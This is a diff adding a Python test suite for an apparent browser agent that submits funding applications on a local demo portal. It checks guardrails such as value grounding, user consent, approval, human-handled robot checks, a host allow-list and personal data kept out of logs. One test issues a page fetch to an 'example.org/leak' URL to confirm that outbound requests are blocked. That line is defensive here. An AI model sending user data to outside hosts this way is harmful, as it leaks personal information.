@@ -1,0 +1,439 @@
+"""Tests of the submission agent against the demo portal in a real browser (no model is called). Run from the project root:
+
+    python -m submitter.test_submitter          # drives your installed Edge or Chrome (PORTAL_BROWSER=<path> to choose another)
+
+What is checked: the guardrails (grounding, consent, approval, robot check, host allow-list, no values in the log) and that the rule-based
+baseline completes the portal on several variants and for both programmes. The Gemini policy is tested with a fake transport only."""
+import functools
+import http.server
+import json
+import os
+import tempfile
+import threading
+import unittest
+from pathlib import Path
+
+from dossier import sample as S
+from submitter.agent import run_agent, verify_receipt
+from submitter.browser import Portal
+from submitter.facts import build_facts
+from submitter.policy import GeminiPolicy, rule_policy
+from submitter.run import PROGRAMS, sample_files, sample_record
+
+PORTAL_DIR = Path(__file__).resolve().parent.parent / "portal"
+TODAY = "2026-12-16"
+
+
+class Server:
+    def __enter__(self):
+        h = functools.partial(http.server.SimpleHTTPRequestHandler, directory=str(PORTAL_DIR))
+        h.log_message = lambda *a, **k: None
+        self.httpd = http.server.ThreadingHTTPServer(("127.0.0.1", 0), h)
+        self.base = f"http://127.0.0.1:{self.httpd.server_address[1]}/index.html"
+        threading.Thread(target=self.httpd.serve_forever, daemon=True).start()
+        return self
+
+    def __exit__(self, *a):
+        self.httpd.shutdown()
+        self.httpd.server_close()
+
+
+def facts_for(files=None, record=None):
+    f = build_facts(S.SAMPLE_IDENTITY, S.SAMPLE_PROFILE, record or S.SAMPLE_RECORD, files if files is not None else FILES)
+    f.add("portail.identifiant", "Adresse e-mail du compte du portail", "demo@guichet-demo.example")
+    f.add("portail.code_acces", "Code d'accès du compte du portail", "000000")
+    return f
+
+
+FILES = None
+
+
+class FactsTests(unittest.TestCase):
+    def setUp(self):
+        self.f = facts_for(files={})
+
+    def test_format_changes_are_allowed(self):
+        self.assertTrue(self.f.grounded("0600000000", "contact.telephone")[0])
+        self.assertTrue(self.f.grounded("02/05/1994", "identite.date_naissance")[0])
+        self.assertTrue(self.f.grounded("01/03/2027", "projet.date_demarrage")[0])      # 'mars 2027'
+        self.assertTrue(self.f.grounded("350000", "financement.investissement_total_mad")[0])
+
+    def test_invented_values_are_refused(self):
+        self.assertFalse(self.f.grounded("0611111111", "contact.telephone")[0])
+        self.assertFalse(self.f.grounded("01/04/2027", "projet.date_demarrage")[0])
+        self.assertFalse(self.f.grounded("AB123457", "identite.cin")[0])
+        self.assertFalse(self.f.grounded("AB123456", "contact.telephone")[0])           # right value, wrong source
+        self.assertFalse(self.f.grounded("AB123456", [])[0])
+        self.assertFalse(self.f.grounded("x", "no.such.key")[0])
+
+    def test_shortened_text_is_fine_added_text_is_not(self):
+        text = S.SAMPLE_RECORD["project_summary"]
+        self.assertTrue(self.f.grounded(text[:120], "projet.description")[0])
+        self.assertFalse(self.f.grounded(text[:120] + " nous garantissons un chiffre d'affaires de dix millions de dirhams", "projet.description")[0])
+
+    def test_the_financing_plan_facts_balance(self):
+        g = lambda k: int(self.f.get(k))
+        self.assertEqual(g("financement.montant_demande_mad") + g("financement.apport_personnel_mad"), g("financement.investissement_total_mad"))
+
+    def test_missing_documents_are_listed_as_unavailable(self):
+        docs = {d["document"]: d["available"] for d in self.f.doc_listing()}
+        self.assertFalse(docs["cin_copy"])
+        self.assertFalse(docs["bank_letter"])
+
+
+class Base(unittest.TestCase):
+    @classmethod
+    def setUpClass(cls):
+        global FILES
+        FILES = sample_files("intelaka")
+        cls.srv = Server().__enter__()
+        cls.tmp = tempfile.TemporaryDirectory()
+        cls.cin = os.path.join(cls.tmp.name, "CIN recto verso.pdf")        # a name the portal refuses: the agent must rename it
+        Path(cls.cin).write_bytes(b"%PDF-1.4 fake cin\n")
+        cls.letter = os.path.join(cls.tmp.name, "lettre_banque.pdf")
+        Path(cls.letter).write_bytes(b"%PDF-1.4 fake letter\n")
+
+    @classmethod
+    def tearDownClass(cls):
+        cls.srv.__exit__()
+        cls.tmp.cleanup()
+
+    def answers(self, confirm=True, bank="Banque Atlas Démo"):
+        self.asked = []
+
+        def ask(q, kind, options, document):
+            self.asked.append((kind, document, q))
+            if kind == "confirm":
+                return confirm
+            if kind == "file":
+                return self.letter if document == "bank_letter" else self.cin
+            if kind == "choice":
+                return bank if bank in options else next((o for o in options if o and not o.startswith(("—", "-"))), bank)
+            low = q.lower()
+            return ("2.8" if "ratio" in low else "123456789" if "consulaire" in low else "4000" if "salaire" in low
+                    else "200000" if "crédit" in low or "credit" in low else "inconnu")
+        return ask
+
+    def go(self, qs="captcha=off", program="intelaka", approve=True, ask=None, human=None, files=None, max_steps=90, facts=None, headed=False):
+        if facts is None:
+            if program != "intelaka" and files is None:
+                facts = facts_for(files=sample_files(program), record=sample_record(program))
+            else:
+                facts = facts_for(files=files)
+        pol = rule_policy(facts, program)
+        with Portal(f"{self.srv.base}?today={TODAY}&{qs}", approve=(lambda s: approve)) as portal:
+            res = run_agent(pol, portal, facts, ask=ask or self.answers(), human=(human(portal) if human else None), max_steps=max_steps)
+            self.page_text = portal.page.inner_text("main")
+            self.has_reference = portal.page.locator("#reference").count()
+        self.facts = facts
+        return res
+
+
+class TestRuns(Base):
+    def test_intelaka_submitted_and_verified(self):
+        res = self.go()
+        self.assertEqual(res["status"], "submitted", res)
+        self.assertTrue(res["verified"], res["problems"])
+        self.assertRegex(res["reference"], r"^DEMO-2026-[0-9A-F]{8}$")
+        self.assertEqual(res["blocked_requests"], [])
+        self.assertLess(res["steps"], 60)
+
+    def test_what_the_user_was_asked(self):
+        self.go()
+        kinds = sorted(k for k, _, _ in self.asked)
+        self.assertEqual(kinds, ["choice", "confirm", "file"])      # the bank, the declarations, the ID card copy
+
+    def test_file_with_a_refused_name_is_renamed(self):
+        res = self.go()
+        up = [e for e in res["events"] if e["tool"] == "upload"]
+        self.assertTrue(any(not e["ok"] for e in up), "the portal should have refused 'CIN recto verso.pdf' once")
+        self.assertTrue(any(e["ok"] and e.get("document") == "cin_copy" for e in up))
+
+    def test_damane_express_needs_the_bank_letter(self):
+        res = self.go(program="damane_express")
+        self.assertEqual(res["status"], "submitted", res)
+        self.assertIn("bank_letter", [d for k, d, _ in self.asked if k == "file"])
+        self.assertIn("Programme B", self.page_text)
+
+    def test_several_variants_of_the_portal(self):
+        for v in (1, 2, 3, 5, 8, 12):
+            res = self.go(qs=f"captcha=off&variant={v}")
+            self.assertEqual(res["status"], "submitted", f"variant {v}: {res['summary']} {res['errors']} errors")
+            self.assertTrue(res["verified"], f"variant {v}: {res['problems']}")
+
+    def test_pdf_only_mode_stops_with_a_clear_reason(self):
+        res = self.go(qs="captcha=off&pdf_only=1")        # the dossier files are Word: the portal refuses them
+        self.assertNotEqual(res["status"], "submitted")
+        self.assertTrue(any("PDF" in (e.get("error") or "") for e in res["events"]) or res["status"] in ("cannot_continue", "step_limit", "too_many_errors"))
+
+
+class TestEveryProgramme(Base):
+    """Each of the thirteen portal forms is completed by the rule baseline, on the default labels and on one shuffled variant."""
+
+    def test_each_programme_is_submitted_and_verified(self):
+        for pid in PROGRAMS:
+            for qs in ("captcha=off", "captcha=off&variant=3"):
+                with self.subTest(programme=pid, qs=qs):
+                    res = self.go(qs=qs, program=pid)
+                    self.assertEqual(res["status"], "submitted", f"{pid}: {res['summary']} ({res['errors']} errors)")
+                    self.assertTrue(res["verified"], f"{pid}: {res['problems']}")
+                    self.assertEqual(res["blocked_requests"], [])
+
+    def test_the_right_programme_is_chosen(self):
+        for pid, title in (("tahfiz_anapec", "Programme J"), ("start_tpe", "Programme L"), ("mdm_invest", "Programme H"), ("capaccess", "Programme K")):
+            with self.subTest(programme=pid):
+                res = self.go(program=pid)
+                self.assertEqual(res["status"], "submitted", res["summary"])
+                self.assertIn(title, self.page_text)
+
+    def test_the_hiring_incentive_has_no_financing_questions(self):
+        self.go(program="tahfiz_anapec")
+        asked = " ".join(q for _, _, q in self.asked).lower()
+        self.assertNotIn("investissement", asked)
+        self.assertNotIn("apport", asked)
+
+    def test_ceiling_is_respected_by_the_sample_record(self):
+        self.assertEqual(sample_record("start_tpe")["amount_requested_mad"], 50000)
+        self.assertEqual(sample_record("intelaka")["amount_requested_mad"], 250000)
+        r = sample_record("indh_entrepreneurship")
+        self.assertEqual(r["amount_requested_mad"], 100000)
+        self.assertEqual(r["amount_requested_mad"] + r["own_contribution_mad"], 350000)
+
+
+class TestGuardrails(Base):
+    def test_no_approval_no_submission(self):
+        res = self.go(approve=False)
+        self.assertEqual(res["status"], "not_approved")
+        self.assertIsNone(res["reference"])
+        self.assertEqual(self.has_reference, 0)
+
+    def test_declarations_need_the_users_consent(self):
+        res = self.go(ask=self.answers(confirm=False))
+        self.assertNotEqual(res["status"], "submitted")
+        self.assertTrue(any(e["tool"] == "set_checked" and not e["ok"] for e in res["events"]) or res["status"] == "cannot_continue")
+
+    def test_robot_check_goes_to_the_person(self):
+        calls = []
+
+        def human(portal):
+            def solve(reason):
+                calls.append(reason)
+                code = portal.page.evaluate("window.guichetDemo.robotCode")
+                portal.page.fill("#robot-code", code)
+                portal.page.click(".challenge button")
+                return portal.wait_for_human_robot_check(5)
+            return solve
+        res = self.go(qs="test_hooks=1", human=human)
+        self.assertEqual(res["status"], "submitted", res)
+        self.assertEqual(len(calls), 1)
+        self.assertTrue(any(e["tool"] == "hand_to_human" and e["ok"] for e in res["events"]))
+
+    def test_the_agent_cannot_type_the_robot_code(self):
+        from submitter.tools import Toolbox
+        facts = facts_for()
+        with Portal(f"{self.srv.base}?today={TODAY}&test_hooks=1", approve=lambda s: True) as portal:
+            tb = Toolbox(portal, facts)
+            tb.call("read_page", {})
+            for c in ("portail.identifiant", "portail.code_acces"):
+                pass
+            portal.page.evaluate("1")           # the login page has no robot field: build the situation by hand
+            portal.page.goto(f"{self.srv.base}?today={TODAY}&test_hooks=1#/login")
+            tb.snap = {"controls": [{"ref": "r1", "kind": "textbox", "label": "x", "id": "robot-code"}]}
+            out = tb.call("fill", {"ref": "r1", "value": "ABCDE", "source": ["identite.nom"]})
+            self.assertFalse(out["ok"])
+            self.assertIn("hand_to_human", out["error"])
+
+    def test_foreign_hosts_are_blocked(self):
+        with Portal(f"{self.srv.base}?today={TODAY}") as portal:
+            portal.page.evaluate("fetch('https://example.org/leak?x=1').catch(() => 0)")
+            portal.page.wait_for_timeout(500)
+            self.assertTrue(any("example.org" in u for u in portal.blocked))
+
+    def test_the_log_holds_no_personal_values(self):
+        res = self.go()
+        blob = json.dumps(res["events"], ensure_ascii=False)
+        for secret in ("BENNANI", "YOUSSEF", "AB123456", "youssef.test", "0600000000", "Atelier de savons", "12 RUE ATLAS"):
+            self.assertNotIn(secret, blob)
+
+    def test_an_invented_value_is_refused_by_the_toolbox(self):
+        from submitter.tools import Toolbox
+        facts = facts_for()
+        with Portal(f"{self.srv.base}?today={TODAY}") as portal:
+            tb = Toolbox(portal, facts)
+            tb.call("read_page", {})
+            ref = next(c["ref"] for c in tb.snap["controls"] if c["kind"] == "textbox")
+            out = tb.call("fill", {"ref": ref, "value": "pirate@example.com", "source": ["contact.email"]})
+            self.assertFalse(out["ok"])
+            self.assertIn("Refused", out["error"])
+            self.assertEqual(portal.snapshot()["controls"][0]["value"], "")
+
+
+class TestJob(Base):
+    """The separate process the Streamlit page uses: the page answers its questions through files."""
+
+    def test_job_runs_and_the_page_can_answer(self):
+        import time
+        from submitter import job as sjob
+        os.environ["FUNDPILOT_HEADLESS"] = "1"
+        files = {k: v for k, v in sample_files("intelaka").items()}
+        d = sjob.start(f"{self.srv.base}?today={TODAY}&captcha=off", "intelaka", "rules", S.SAMPLE_IDENTITY, S.SAMPLE_PROFILE, S.SAMPLE_RECORD, files)
+        seen = set()
+        try:
+            t0 = time.time()
+            while time.time() - t0 < 150:
+                st = sjob.state(d)
+                if st.get("result"):
+                    break
+                p = st.get("pending")
+                if p and p["type"] == "ask":
+                    seen.add(p["kind"])
+                    sjob.answer(d, True if p["kind"] == "confirm" else (self.cin if p["kind"] == "file" else p["options"][0]))
+                elif p and p["type"] == "approve":
+                    seen.add("approve")
+                    self.assertIn("Récapitulatif", p["summary"])
+                    sjob.answer(d, True)
+                time.sleep(0.4)
+            res = sjob.state(d)["result"]
+            self.assertIsNotNone(res, sjob.worker_log(d))
+            self.assertEqual(res["status"], "submitted", f"{res}\nlast events: {sjob.state(d)['events'][-5:]}\nworker log:\n{sjob.worker_log(d)}")
+            self.assertTrue(res["verified"])
+            self.assertEqual(seen, {"choice", "confirm", "file", "approve"})
+            self.assertNotIn("BENNANI", json.dumps(sjob.state(d)["events"]))
+        finally:
+            sjob.clean(d)
+        self.assertFalse(Path(d).exists())
+
+
+class TestFileAskLimit(unittest.TestCase):
+    """The agent asks for a missing document at most MAX_FILE_ASKS times, then stops and says which one is missing (no browser needed)."""
+
+    class Facts:
+        consent = False
+        files = {}
+
+        def add_answer(self, a):
+            return "k"
+
+    def box(self, answer):
+        from submitter.tools import Toolbox
+        self.calls = []
+
+        def ask(q, kind, options, document):
+            self.calls.append(document)
+            return answer
+        return Toolbox(None, self.Facts(), ask=ask)
+
+    def test_three_failed_asks_then_it_stops_without_asking_a_fourth_time(self):
+        from submitter.tools import MAX_FILE_ASKS
+        tb = self.box(None)
+        for _ in range(MAX_FILE_ASKS):
+            out = tb.call("ask_user", {"question": "Quel fichier ?", "kind": "file", "document": "bank_letter"})
+            self.assertFalse(out["ok"])
+            self.assertIsNone(tb.finished)
+        out = tb.call("ask_user", {"question": "Quel fichier ?", "kind": "file", "document": "bank_letter"})
+        self.assertFalse(out["ok"])
+        self.assertEqual(len(self.calls), MAX_FILE_ASKS)
+        self.assertEqual(tb.finished["outcome"], "cannot_continue")
+        self.assertIn("bank_letter", tb.finished["summary"])
+
+    def test_an_unreadable_file_counts_like_no_answer(self):
+        tb = self.box("C:/nowhere/missing.pdf")
+        for _ in range(3):
+            self.assertFalse(tb.call("ask_user", {"question": "Q", "kind": "file", "document": "cin"})["ok"])
+        tb.call("ask_user", {"question": "Q", "kind": "file", "document": "cin"})
+        self.assertEqual(len(self.calls), 3)
+        self.assertEqual(tb.finished["outcome"], "cannot_continue")
+
+    def test_each_document_has_its_own_count_and_a_good_file_works(self):
+        tb = self.box(None)
+        for _ in range(3):
+            tb.call("ask_user", {"question": "Q", "kind": "file", "document": "cin"})
+        tb.call("ask_user", {"question": "Q", "kind": "file", "document": "bank_letter"})     # another document: still asked
+        self.assertEqual(self.calls.count("bank_letter"), 1)
+        self.assertIsNone(tb.finished)
+        with tempfile.NamedTemporaryFile(suffix=".pdf", delete=False) as f:
+            f.write(b"%PDF-1.4 x")
+        try:
+            ok = self.box(f.name)
+            self.assertTrue(ok.call("ask_user", {"question": "Q", "kind": "file", "document": "cin"})["ok"])
+        finally:
+            os.unlink(f.name)
+
+    def test_other_questions_are_not_limited(self):
+        tb = self.box(None)
+        for _ in range(6):
+            tb.call("ask_user", {"question": "Quel est votre e-mail ?", "kind": "text"})
+        self.assertEqual(len(self.calls), 6)
+        self.assertIsNone(tb.finished)
+
+
+class TestReceiptCheck(unittest.TestCase):
+    def test_a_wrong_receipt_is_caught(self):
+        f = facts_for(files={})
+        good = {"reference": "DEMO-2026-ABCDEF12", "pairs": {"Nom": "BENNANI", "Prénom": "YOUSSEF", "Numéro de CIN": "AB123456", "Montant du financement demandé (MAD)": "250 000 MAD"}}
+        self.assertEqual(verify_receipt(f, good), [])
+        bad = {"reference": "DEMO-2026-ABCDEF12", "pairs": {"Nom": "BENNANI", "Prénom": "YOUSSEF", "Numéro de CIN": "AB123456", "Montant du financement demandé (MAD)": "520 000 MAD"}}
+        self.assertTrue(verify_receipt(f, bad))
+        self.assertTrue(verify_receipt(f, None))
+
+
+class TestGeminiPolicy(unittest.TestCase):
+    def policy(self, replies, **kw):
+        sent = []
+
+        def transport(path, body):
+            sent.append((path, body))
+            r = replies.pop(0)
+            if isinstance(r, Exception):
+                raise r
+            return r
+        facts = facts_for(files={})
+        return GeminiPolicy(facts, "Intelaka", key="test-key", transport=transport, min_interval=0, **kw), sent
+
+    @staticmethod
+    def call(name, args=None, sig=None):
+        part = {"functionCall": {"name": name, "args": args or {}}}
+        if sig:
+            part["thoughtSignature"] = sig
+        return {"candidates": [{"content": {"role": "model", "parts": [part]}}]}
+
+    def test_function_calls_are_returned_and_echoed_back_whole(self):
+        pol, sent = self.policy([self.call("read_page", sig="SIG1"), self.call("finish", {"outcome": "cannot_continue", "summary": "x"})])
+        a = pol.next({"ok": True, "page": "PAGE: Connexion"})
+        self.assertEqual(a, {"tool": "read_page", "args": {}})
+        b = pol.next({"ok": True, "page": "PAGE: Programme"})
+        self.assertEqual(b["tool"], "finish")
+        second = sent[1][1]["contents"]
+        self.assertEqual(second[1]["parts"][0]["thoughtSignature"], "SIG1")                 # echoed untouched
+        self.assertIn("functionResponse", second[2]["parts"][0])
+        body = sent[0][1]
+        self.assertEqual(body["toolConfig"]["functionCallingConfig"]["mode"], "ANY")
+        self.assertIn("read_page", [d["name"] for d in body["tools"][0]["functionDeclarations"]])
+        self.assertNotIn("BENNANI", json.dumps(body))                                       # fact VALUES are never sent up front
+
+    def test_old_pages_are_dropped_from_the_history(self):
+        replies = [self.call("read_page") for _ in range(4)]
+        pol, sent = self.policy(replies)
+        for i in range(4):
+            pol.next({"ok": True, "page": f"PAGE number {i} " + "x" * 50})
+        text = json.dumps(sent[3][1]["contents"])
+        self.assertIn("number 3", text)
+        self.assertNotIn("number 1", text)
+        self.assertIn("older page omitted", text)
+
+    def test_type_names_are_retried_in_capitals_if_the_api_wants_them(self):
+        from rag import gemini
+        pol, sent = self.policy([gemini.GeminiError("HTTP 400: Invalid value at 'tools' (type), \"object\""), self.call("read_page")])
+        self.assertEqual(pol.next({"ok": True, "page": "p"})["tool"], "read_page")
+        self.assertEqual(sent[1][1]["tools"][0]["functionDeclarations"][0]["parameters"]["type"], "OBJECT")
+
+    def test_text_only_answers_are_nudged_then_stopped(self):
+        text = {"candidates": [{"content": {"role": "model", "parts": [{"text": "I think we are done."}]}}]}
+        pol, _ = self.policy([text, text, text])
+        self.assertEqual(pol.next({"ok": True, "page": "p"})["tool"], "read_page")
+        self.assertEqual(pol.next({"ok": True, "page": "p"})["tool"], "read_page")
+        self.assertIsNone(pol.next({"ok": True, "page": "p"}))
+
+
+if __name__ == "__main__":
+    unittest.main(verbosity=2)
